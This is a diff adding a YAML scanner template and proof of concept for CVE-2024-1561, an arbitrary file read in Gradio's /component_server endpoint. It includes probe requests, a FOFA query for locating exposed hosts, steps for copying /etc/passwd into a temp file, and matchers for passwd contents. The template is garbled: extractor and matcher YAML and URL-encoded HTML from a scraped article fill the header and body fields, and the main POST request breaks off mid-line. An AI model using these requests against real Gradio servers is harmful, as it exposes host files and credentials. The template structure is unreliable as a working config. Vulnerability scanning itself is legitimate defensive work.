@@ -1,0 +1,141 @@
+Id:
+VulnIde: 'vuln-Tss-5160'
+Name: 'pythonGradio-component_server任意文件读取漏洞复现(CVE-2024-1561)'
+CVEId: 'CVE-2024-1561'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/config'
+    Headers: |-
+      extractors: 
+    PostData: |-
+      - type: json
+      name: first-component
+      part: body
+      group: 1
+      json:
+      - '.components[0].id'
+      internal: true
+      - raw:
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/file={{tmpath}}'
+    Headers: |-
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - regex('root:.*:0:0:', body)
+      - 'contains(header, "text/plain")'
+      condition: and
+      %3C/pre%3E
+      %3Ch3%3E修复建议%3C/h3%3E
+      %3Cp%3E1、请联系厂商进行修复。%3Cbr%3E
+      2、如非必要，禁止公网访问该系统。%3Cbr%3E
+      3、设置白名单访问。%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3E原文: %3Ca href="https://www.yuque.com/lemonlove7/wiki/io5yb3md434p03r9"%3Ehttps://www.yuque.com/lemonlove7/wiki/io5yb3md434p03r9%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      # python Gradio-component_server 任意文件读取漏洞复现(CVE-2024-1561)
+      ### 漏洞描述
+      Gradio是一个开源的Python库，用于创建机器学习模型的交互式界面。它使得展示和测试模型变得简单快捷，无需深入了解复杂的前端技术。广泛应用于数据科学、教育、研究和软件开发领域，尤其适合于快速原型设计、模型验证、演示和教学。Gradio的/component_server接口不正确地允许使用攻击者控制的参数调用Component类的任何方法。具体来说，通过利用Block类的move_resource_to_block_cache()方法，攻击者可以将文件系统上的任何文件复制到临时目录，然后检索它。该漏洞允许未经授权的本地文件读取访问，尤其是当应用程序通过launch(share=True)暴露到互联网时，从而允许远程攻击者读取主机机器上的文件。此外，托管在huggingface.co上的gradio应用也受到影响，可能导致敏感信息，如存储在环境变量中的API密钥和凭据的泄露。
+      ### 漏洞复现
+      1、fofa
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】pythonGradio-component_server任意文件读取漏洞复现(CVE-2024-1561)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3Epython Gradio-component_server 任意文件读取漏洞复现(CVE-2024-1561)%3C/h1%3E
+  %3Ch3%3E漏洞描述%3C/h3%3E
+  %3Cp%3EGradio是一个开源的Python库，用于创建机器学习模型的交互式界面。它使得展示和测试模型变得简单快捷，无需深入了解复杂的前端技术。广泛应用于数据科学、教育、研究和软件开发领域，尤其适合于快速原型设计、模型验证、演示和教学。Gradio的/component_server接口不正确地允许使用攻击者控制的参数调用Component类的任何方法。具体来说，通过利用Block类的move_resource_to_block_cache()方法，攻击者可以将文件系统上的任何文件复制到临时目录，然后检索它。该漏洞允许未经授权的本地文件读取访问，尤其是当应用程序通过launch(share=True)暴露到互联网时，从而允许远程攻击者读取主机机器上的文件。此外，托管在huggingface.co上的gradio应用也受到影响，可能导致敏感信息，如存储在环境变量中的API密钥和凭据的泄露。%3C/p%3E
+  %3Ch3%3E漏洞复现%3C/h3%3E
+  %3Cp%3E1、fofa%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ebody="__gradio_mode__"
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529097630465.png" alt="image"%3E%3Cbr%3E
+  2、部分界面如下%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718529097520850.png" alt="image"%3E%3Cbr%3E
+  3、请求/config文件获取components的id值%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718529097409960.png" alt="image"%3E%3Cbr%3E
+  4、携带获取得id值将/etc/passwd文件的内容写入临时文件%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /component_server HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Vers
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-7386）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107386
+  https://github.com/DiabloHTB/CVE-2024-1561
+  https://nvd.nist.gov/vuln/detail/CVE-2024-1561
+  https://github.com/gradio-app/gradio/commit/24a583688046867ca8b8b02959c441818bdb34a2
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: pythonGradio-component_server任意文件读取漏洞复现(CVE-2024-1561)
+    Description: |
+      【语料描述】pythonGradio-component_server任意文件读取漏洞复现(CVE-2024-1561)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3Epython Gradio-component_server 任意文件读取漏洞复现(CVE-2024-1561)%3C/h1%3E
+      %3Ch3%3E漏洞描述%3C/h3%3E
+      %3Cp%3EGradio是一个开源的Python库，用于创建机器学习模型的交互式界面。它使得展示和测试模型变得简单快捷，无需深入了解复杂的前端技术。广泛应用于数据科学、教育、研究和软件开发领域，尤其适合于快速原型设计、模型验证、演示和教学。Gradio的/component_server接口不正确地允许使用攻击者控制的参数调用Component类的任何方法。具体来说，通过利用Block类的move_resource_to_block_cache()方法，攻击者可以将文件系统上的任何文件复制到临时目录，然后检索它。该漏洞允许未经授权的本地文件读取访问，尤其是当应用程序通过launch(share=True)暴露到互联网时，从而允许远程攻击者读取主机机器上的文件。此外，托管在huggingface.co上的gradio应用也受到影响，可能导致敏感信息，如存储在环境变量中的API密钥和凭据的泄露。%3C/p%3E
+      %3Ch3%3E漏洞复现%3C/h3%3E
+      %3Cp%3E1、fofa%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ebody="__gradio_mode__"
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529097630465.png" alt="image"%3E%3Cbr%3E
+      2、部分界面如下%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718529097520850.png" alt="image"%3E%3Cbr%3E
+      3、请求/config文件获取components的id值%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718529097409960.png" alt="image"%3E%3Cbr%3E
+      4、携带获取得id值将/etc/passwd文件的内容写入临时文件%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /component_server HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Vers
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-7386）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-7386)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-7386). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
